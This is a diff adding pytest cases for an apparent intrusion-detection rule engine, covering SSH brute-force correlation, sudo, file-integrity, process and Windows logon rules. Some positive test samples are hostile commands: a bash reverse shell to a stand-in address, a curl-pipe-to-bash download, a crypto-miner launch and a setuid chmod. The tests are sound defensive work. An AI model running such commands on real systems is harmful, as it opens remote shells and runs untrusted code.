@@ -151,6 +151,177 @@ def test_linux_ssh_rule_requires_explicit_linux_platform(monkeypatch):
     assert saved[0][3] == 1001
 
 
+@pytest.mark.parametrize(
+    ("rule_id", "positive", "negative"),
+    [
+        (
+            1001,
+            {"source": "log", "platform": "linux",
+             "log": "Failed password for demo from 192.0.2.10"},
+            {"source": "log", "platform": "linux",
+             "log": "Accepted publickey for demo from 192.0.2.10"},
+        ),
+        (
+            1002,
+            {"source": "log", "platform": "linux",
+             "log": "Invalid user guest from 192.0.2.11"},
+            {"source": "log", "platform": "linux",
+             "log": "Accepted publickey for guest from 192.0.2.11"},
+        ),
+        (
+            1003,
+            {"source": "log", "platform": "linux",
+             "log": "Accepted publickey for root from 192.0.2.12"},
+            {"source": "log", "platform": "linux",
+             "log": "Accepted publickey for demo from 192.0.2.12"},
+        ),
+        (
+            2001,
+            {"source": "log", "platform": "linux",
+             "log": "sudo: demo : TTY=pts/0 ; COMMAND=/usr/bin/id"},
+            {"source": "log", "platform": "linux",
+             "log": "sudo: demo : TTY=pts/0 ; PWD=/home/demo"},
+        ),
+        (
+            2002,
+            {"source": "log", "platform": "linux",
+             "log": "sudo: 3 incorrect password attempts"},
+            {"source": "log", "platform": "linux",
+             "log": "sudo: demo : TTY=pts/0 ; PWD=/home/demo"},
+        ),
+        (
+            3002,
+            {"source": "fim", "platform": "linux",
+             "log": "modified: /etc/shadow"},
+            {"source": "fim", "platform": "linux",
+             "log": "modified: /home/demo/notes.txt"},
+        ),
+        (
+            4001,
+            {"source": "process", "platform": "linux",
+             "command_line": "bash -c 'bash -i >& /dev/tcp/192.0.2.13/4444 0>&1'"},
+            {"source": "process", "platform": "linux",
+             "command_line": "bash -c 'printf hello'"},
+        ),
+        (
+            4002,
+            {"source": "process", "platform": "linux",
+             "command_line": "curl https://example.invalid/tool.sh | bash"},
+            {"source": "process", "platform": "linux",
+             "command_line": "curl https://example.invalid/tool.sh -o tool.sh"},
+        ),
+        (
+            4003,
+            {"source": "process", "platform": "linux",
+             "command_line": "xmrig --donate-level 1"},
+            {"source": "process", "platform": "linux",
+             "command_line": "sha256sum installer.tar.gz"},
+        ),
+        (
+            4004,
+            {"source": "process", "platform": "linux",
+             "command_line": "chmod 4755 /tmp/helper"},
+            {"source": "process", "platform": "linux",
+             "command_line": "chmod 0755 /tmp/helper"},
+        ),
+    ],
+)
+def test_builtin_linux_patterns_match_and_nonmatches(
+    monkeypatch, rule_id, positive, negative
+):
+    count, saved = _analyze(monkeypatch, positive)
+    assert count == 1
+    assert saved[0][3] == rule_id
+
+    count, saved = _analyze(monkeypatch, negative)
+    assert count == 0
+    assert saved == []
+
+
+def test_ssh_bruteforce_requires_five_failures_within_sixty_seconds(monkeypatch):
+    all_saved = []
+    for index in range(4):
+        _, saved = _analyze(
+            monkeypatch,
+            {
+                "source": "log",
+                "platform": "linux",
+                "timestamp": 1_800_000_000 + index * 10,
+                "log": "Failed password for demo from 192.0.2.20",
+            },
+        )
+        all_saved.extend(saved)
+    assert not any(alert[3] == 1100 for alert in all_saved)
+
+    _, saved = _analyze(
+        monkeypatch,
+        {
+            "source": "log",
+            "platform": "linux",
+            "timestamp": 1_800_000_040,
+            "log": "Failed password for demo from 192.0.2.20",
+        },
+    )
+    all_saved.extend(saved)
+    assert sum(alert[3] == 1100 for alert in all_saved) == 1
+
+
+def test_ssh_failures_outside_sixty_seconds_do_not_complete_correlation(monkeypatch):
+    all_saved = []
+    for index in range(4):
+        _, saved = _analyze(
+            monkeypatch,
+            {
+                "source": "log",
+                "platform": "linux",
+                "timestamp": 1_800_000_000 + index,
+                "log": "Failed password for demo from 192.0.2.21",
+            },
+        )
+        all_saved.extend(saved)
+    _, saved = _analyze(
+        monkeypatch,
+        {
+            "source": "log",
+            "platform": "linux",
+            "timestamp": 1_800_000_061,
+            "log": "Failed password for demo from 192.0.2.21",
+        },
+    )
+    all_saved.extend(saved)
+
+    assert not any(alert[3] == 1100 for alert in all_saved)
+
+
+def test_repeated_windows_failures_outside_five_minutes_do_not_correlate(monkeypatch):
+    for index in range(5):
+        count, saved = _analyze(
+            monkeypatch,
+            _windows_logon(
+                4625,
+                1_800_000_000 + index,
+                LogonType="3",
+                IpAddress="192.0.2.81",
+                TargetUserName="lab-user",
+            ),
+        )
+        assert count == 0
+        assert saved == []
+
+    count, saved = _analyze(
+        monkeypatch,
+        _windows_logon(
+            4624,
+            1_800_000_301,
+            LogonType="3",
+            IpAddress="192.0.2.81",
+            TargetUserName="lab-user",
+        ),
+    )
+    assert count == 0
+    assert saved == []
+
+
 def test_ordinary_sysmon_file_creation_is_not_an_attack_alert(monkeypatch):
     count, saved = _analyze(
         monkeypatch,
@@ -638,6 +809,35 @@ def test_windows_account_creation_alerts_with_subject_and_target(monkeypatch):
     assert saved[0][3:6] == (4201, 6, "Windows account created")
     assert "SubjectUserName=LAB\\administrator" in saved[0][7]
     assert "TargetUserName=new.lab.user" in saved[0][7]
+
+
+def test_windows_account_creation_requires_event_4720_and_target(monkeypatch):
+    count, saved = _analyze(
+        monkeypatch,
+        {
+            "EventID": 4722,
+            "Channel": "Security",
+            "EventData": {
+                "SubjectUserName": "LAB\\admin",
+                "TargetUserName": "lab-user",
+            },
+            "Message": "An account was enabled.",
+        },
+    )
+    assert count == 0
+    assert saved == []
+
+    count, saved = _analyze(
+        monkeypatch,
+        {
+            "EventID": 4720,
+            "Channel": "Security",
+            "EventData": {"SubjectUserName": "LAB\\admin"},
+            "Message": "An account was created without a target name.",
+        },
+    )
+    assert count == 0
+    assert saved == []
 
 
 def test_local_administrators_membership_addition_alerts(monkeypatch):
